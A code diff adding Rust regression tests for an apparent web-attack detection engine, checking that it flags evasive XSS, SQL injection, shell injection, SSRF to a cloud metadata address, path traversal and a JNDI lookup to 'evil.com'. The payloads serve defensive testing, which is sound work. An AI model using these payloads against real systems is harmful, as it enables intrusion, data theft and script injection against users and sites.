@@ -592,3 +592,301 @@ fn nul_smuggled_sink_after_an_earlier_nul() {
         );
     }
 }
+
+/// Security-audit regressions for Batch 4A (decode, context, engine work budget).
+#[test]
+fn batch_4a_decode_context_engine_security_regressions() {
+    let eng = engine();
+
+    // 1. Deep path prefix cannot hide a trailing standard-Base64 segment containing `/`.
+    // Base64 of `'<script>alert(1)</script>??'` -> contains `/` in standard Base64.
+    // `PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPj8/` = `<img src=x onerror=alert(1)>??`
+    let deep_b64 = b"/a/b/c/d/e/f/g/PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPj8/";
+    let rep = eng.inspect(deep_b64);
+    assert!(
+        rep.best
+            .as_ref()
+            .is_some_and(|b| b.finding.tier == Tier::High),
+        "deep path trailing base64 with '/': {}",
+        describe(&rep)
+    );
+
+    // 2. Transport header `q` parameter must be strict RFC 9110 qvalue (non-qvalue or
+    //    other parameter names must NOT bypass inspection).
+    for (name, val) in [
+        ("Accept-Language", "en-US;q=${jndi:ldap://evil.com/a}"),
+        ("Accept-Language", "en-US;x=<script>alert(1)</script>"),
+        ("Accept-Encoding", "gzip;q=1.5;x=' UNION SELECT 1--"),
+        ("Accept-Language", "en-US;q=0.9%27%20UNION%20SELECT%20password%20FROM%20users--"),
+    ] {
+        let ctx = FieldContext::new(Surface::Header).with_name(name);
+        let r = eng.inspect_field(&ctx, val.as_bytes());
+        assert!(
+            r.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier >= Tier::Medium),
+            "transport header {name}={val:?} bypassed: {}",
+            describe(&r)
+        );
+    }
+
+    // 3. Engine unified work-budget cutoff reports `engine.over_budget` when
+    //    outer variant loops break on `work_left == 0`.
+    let mut tight_cfg = Config::default().with_decode();
+    tight_cfg.max_work_bytes = 64;
+    let tight = Engine::new(tight_cfg);
+    let big_encoded = format!("%20{}", "a".repeat(256));
+    let r = tight.inspect(big_encoded.as_bytes());
+    assert!(
+        !silent_clean(&r),
+        "tight work budget failed open: {}",
+        describe(&r)
+    );
+}
+
+/// Security-audit regressions for Batch 4C (XSS HTML/URI/breakout & JS parser).
+#[test]
+fn batch_4c_xss_js_security_regressions() {
+    let eng = engine();
+    let assert_high = |input: &[u8], label: &str| {
+        let rep = eng.inspect(input);
+        assert!(
+            rep.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier == Tier::High),
+            "{label}: {}",
+            describe(&rep)
+        );
+    };
+
+    // HTML5 `--!>` comment close
+    assert_high(b"<!-- comment --!><script>alert(1)</script>", "html5 --!> close");
+
+    // Expanded RAWTEXT close tags
+    assert_high(b"<title>x</title><img src=x onerror=alert(1)>", "rawtext title");
+    assert_high(b"<xmp>x</xmp><svg onload=alert(1)>", "rawtext xmp");
+
+    // Hybrid HTML5/IE backtick attribute quoting
+    assert_high(b"<a title=`x` onmouseover=alert(1)>", "ie backtick attr");
+    assert_high(b"<img alt=`a><script>alert(1)</script>", "html5 unquoted backtick >");
+
+    // Tail window after MAX_TOKENS benign tags
+    let mut many_tags = "<a>".repeat(600).into_bytes();
+    many_tags.extend_from_slice(b"<script>alert(1)</script>");
+    assert_high(&many_tags, "tail window after 600 tags");
+
+    // SVG animate values + SVG script href / xlink:href
+    assert_high(
+        b"<svg><animate attributeName=href values=\"#;javascript:alert(1)\"></svg>",
+        "svg animate values",
+    );
+    assert_high(
+        b"<svg><script href=\"data:text/html,<script>alert(1)</script>\"/></svg>",
+        "svg script href",
+    );
+    assert_high(
+        b"<svg><script xlink:href=\"javascript:alert(1)\"/></svg>",
+        "svg script xlink:href",
+    );
+
+    // Multi-match Stage 2b javascript: URI
+    assert_high(
+        b"javascript:void(0) ... javascript:alert(1)",
+        "second javascript: uri",
+    );
+
+    // Multi-char JS breakout delimiters, newline ASI, backtick host, nested `${...}`, >1 quote
+    for (payload, label) in [
+        (&b"'||alert(1)//"[..], "js ||"),
+        (b"'&&alert(1)//", "js &&"),
+        (b"'??alert(1)//", "js ??"),
+        (b"'\nalert(1)//", "js newline asi"),
+        (b"`;alert(1)//", "js backtick breakout"),
+        (b"`${alert(1)}`", "js template interp"),
+        (b"`${({a:1},alert(1))}`", "js nested brace template"),
+        (b"`${1}${alert(1)}`", "js second template interp"),
+        (b"'a','b','c','d','e';alert(1)//", "js later quote breakout"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // JS lexer/parser edge cases: unlimited leading zeros in \u{...}, optional chaining,
+    // U+2028/NBSP whitespace, regex after keywords/blocks, BigInt/spread/++/labels, comment sandwich.
+    for (payload, label) in [
+        (&b"<script>\\u{00000061}lert(1)</script>"[..], "js \\u{00000061}"),
+        (b"<script>window?.['alert']?.(1)</script>", "js optional chaining"),
+        ("';\u{2028}alert\u{00A0}(1)//".as_bytes(), "js U+2028 + NBSP"),
+        (b"<script>function f(){return /a/g; alert(1)}</script>", "js regex after return"),
+        (b"<script>if (x) /a/g; alert(1)</script>", "js regex after if()"),
+        (b"<script>{ } /a/g; alert(1)</script>", "js regex after block"),
+        (b"';1n+.5;a++;lbl:alert(...[1])//", "js bigint/dot5/inc/label/spread"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // Comment-sandwiched JS > 16 KiB
+    let sandwich = format!(
+        "';/*{}*/alert(1)/*{}*/",
+        "a".repeat(17 * 1024),
+        "b".repeat(17 * 1024)
+    );
+    assert_high(sandwich.as_bytes(), "js 17KiB comment sandwich");
+
+    // Deeply nested JS sets over_budget (never silently clean)
+    let deep_js = format!(
+        "<script>{}alert(1){}</script>",
+        "(".repeat(40),
+        ")".repeat(40)
+    );
+    let rep = eng.inspect(deep_js.as_bytes());
+    assert!(!silent_clean(&rep), "deep nested js: {}", describe(&rep));
+
+    // Re-audit regressions (Alerts 1-9):
+    // 1. Forged PNG + attr / `</a>` / `<!-->` token exhaustion + trailing padding
+    let png_hdr = b"\x89PNG\r\n\x1a\n\x00\x00\x00\x0dIHDR";
+    for (label, flood) in [
+        ("forged png attr flood", format!("<a {}>", "x ".repeat(16_384))),
+        ("forged png close-tag flood", "</a>".repeat(16_384)),
+        ("forged png comment flood", "<!-->".repeat(16_384)),
+    ] {
+        let mut payload = png_hdr.to_vec();
+        payload.extend_from_slice(flood.as_bytes());
+        payload.extend_from_slice(b"<script>alert(1)</script>");
+        payload.extend_from_slice(&vec![b'A'; 4200]);
+        let r = eng.inspect(&payload);
+        assert!(
+            r.best.is_some(),
+            "{label} must emit xss.over_budget or higher: {}",
+            describe(&r)
+        );
+    }
+
+    // 2. QueryDsl key/pair policy must not shadow High SQL/Shell/SSRF/Path with demoted NoSQL
+    for key in [
+        "a[$ne]' UNION SELECT password FROM users--",
+        "a[$ne]; cat /etc/passwd",
+        "a[$ne] http://169.254.169.254/latest/meta-data/",
+        "a[$ne]/../../../../etc/passwd",
+    ] {
+        let ctx = FieldContext {
+            surface: Surface::QueryValue,
+            name: Some(key),
+            content_type: None,
+            content_kind: wafi_semantic::context::ContentKind::QueryDsl,
+        };
+        let r = eng.inspect_field(&ctx, b"1");
+        assert!(
+            r.best.as_ref().is_some_and(|b| b.finding.tier == Tier::High),
+            "QueryDsl key={key} must keep High non-NoSQL finding: {}",
+            describe(&r)
+        );
+    }
+
+    // 3. JS breakout delimiters: comments after quote, non-ASCII WS/LT, `]` bracket
+    for (payload, label) in [
+        (&b"'//\nalert(1)"[..], "js // newline after quote"),
+        (b"'/*x*/;alert(1)//", "js block comment + ; after quote"),
+        (b"'/**/+alert(1)//", "js block comment + op after quote"),
+        ("'\u{2028}alert(1)//".as_bytes(), "js U+2028 ASI after quote"),
+        ("'\u{2029}alert(1)//".as_bytes(), "js U+2029 ASI after quote"),
+        (b"'\x0b;alert(1)//", "js VT ws after quote"),
+        ("'\u{00a0};alert(1)//".as_bytes(), "js NBSP ws after quote"),
+        (b"'];alert(1)//", "js single bracket breakout"),
+        (b"\"];alert(1)//", "js double bracket breakout"),
+        (b"`];alert(1)//", "js backtick bracket breakout"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 4. Escaped quote exhaustion, >8 benign `${1}` exhaustion, and comments/regex inside `${...}`
+    let esc_quotes = format!("{}\";alert(1)//", "\\\";".repeat(20));
+    assert_high(esc_quotes.as_bytes(), "js escaped quote flood");
+    let tpl_flood = format!("{}${{alert(1)}}", "${1}".repeat(40));
+    assert_high(tpl_flood.as_bytes(), "js template flood");
+    for (payload, label) in [
+        (&b"${/*}*/alert(1)}"[..], "js template block comment }"),
+        (b"${//}\nalert(1)}", "js template line comment }"),
+        (b"${/}/,alert(1)}", "js template regex literal }"),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 5. Phase 2 homogeneous depth-limit cross-step probe (`url^4(base64(xss))`)
+    let mut u4_b64 = b"PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==".to_vec();
+    for _ in 0..4 {
+        let mut next = Vec::new();
+        for &b in &u4_b64 {
+            next.extend_from_slice(format!("%{b:02X}").as_bytes());
+        }
+        u4_b64 = next;
+    }
+    let r = eng.inspect(&u4_b64);
+    assert!(!silent_clean(&r), "url^4(base64(xss)) must not be silent_clean: {}", describe(&r));
+
+    // 6. HTML5 first-attribute-wins on `<animate>`, `<set>`, `<meta>`
+    for (payload, label) in [
+        (
+            &b"<svg><a><animate attributeName=\"href\" attributeName=\"x\" to=\"java&#x09;script:alert(1)\"></a></svg>"[..],
+            "svg animate dup attributeName",
+        ),
+        (
+            b"<svg><a><animate attributeName=\"href\" to=\"java&#x09;script:alert(1)\" to=\"x\"></a></svg>",
+            "svg animate dup to",
+        ),
+        (
+            b"<svg><set attributeName=\"onbegin\" attributeName=\"x\" to=\"alert(1)\">",
+            "svg set dup attributeName",
+        ),
+        (
+            b"<meta http-equiv=\"refresh\" http-equiv=\"x\" content=\"0;url=java&#x09;script:alert(1)\">",
+            "meta dup http-equiv",
+        ),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 7. `<noscript>` mXSS with whitespace or `/` before `>`
+    for (payload, label) in [
+        (
+            &b"<noscript><p title=\"</noscript ><img src=x onerror=alert(1)>\">"[..],
+            "noscript mxss space before >",
+        ),
+        (
+            b"<noscript><p title=\"</noscript/x><img src=x onerror=alert(1)>\">",
+            "noscript mxss slash attr before >",
+        ),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 8. `token-<b64-with-slash>` and `token_<b64-with-slash>` Base64 decoding
+    for (payload, label) in [
+        (
+            &b"token-PGltZyBzcmM9Pz8/IG9uZXJyb3I9YWxlcnQoIj8/PyIpPg=="[..],
+            "b64 after dash delimiter",
+        ),
+        (
+            b"token_PGltZyBzcmM9Pz8/IG9uZXJyb3I9YWxlcnQoIj8/PyIpPg==",
+            "b64 after underscore delimiter",
+        ),
+    ] {
+        assert_high(payload, label);
+    }
+
+    // 9. `Accept` / `Content-Type` header with `../.env` must not be exempted from Path
+    for hdr in ["Accept", "Content-Type"] {
+        let ctx = FieldContext {
+            surface: Surface::Header,
+            name: Some(hdr),
+            content_type: None,
+            content_kind: wafi_semantic::context::ContentKind::Plain,
+        };
+        let r = eng.inspect_field(&ctx, b"../.env");
+        assert!(
+            r.best.as_ref().is_some_and(|b| b.finding.tier == Tier::High),
+            "{hdr}: ../.env must detect path traversal: {}",
+            describe(&r)
+        );
+    }
+}
+
